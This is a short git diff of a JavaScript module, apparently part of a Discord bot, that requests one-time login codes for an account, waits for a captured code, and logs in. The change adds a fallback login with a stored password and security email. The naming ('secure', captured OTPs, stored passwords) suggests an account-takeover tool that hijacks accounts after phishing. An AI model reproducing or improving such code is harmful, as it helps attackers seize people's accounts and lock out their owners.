@@ -156,10 +156,11 @@ module.exports = {
         }
 
         let secEmail1 = profiles.Credentials.OtcLoginEligibleProofs[0];
-        const otpSent = await sendotp(email, secEmail1.data);
+        const targetLoginEmail = data.email2 || email;
+        const otpSent = await sendotp(targetLoginEmail, secEmail1.data);
 
         // --- Wait for OTP loop ---
-        const waitForOtp = async (startTime, secEmail, timeoutMs = 120000, intervalMs = 5000) => {
+        const waitForOtp = async (startTime, secEmail, timeoutMs = 120000, intervalMs = 3000) => {
             const deadline = Date.now() + timeoutMs;
             while (Date.now() < deadline) {
                 try {
@@ -178,12 +179,23 @@ module.exports = {
             code = await waitForOtp(time, data.secEmail);
         }
 
+        let host = null;
         if (otpSent && code) {
-            const host = await login({ email: data.email2, id: secEmail1.data, code: code }, null);
+            host = await login({ email: targetLoginEmail, id: secEmail1.data, code: code }, null);
             if (!host) {
                 return couldntFullSecure(interaction, data, "OTP Disabled before login!");
             }
+        } else {
+            // Fallback to password + security email proof login if OTP email wasn't captured
+            host = await login({
+                email: targetLoginEmail,
+                password: data.password,
+                secId: secEmail1 ? secEmail1.data : null,
+                secEmail: data.secEmail
+            }, null);
+        }
 
+        if (host) {
             // continue securing...
             const processEndTime = Date.now();
             const rectaken = (processEndTime - processStartTime) / 1000;
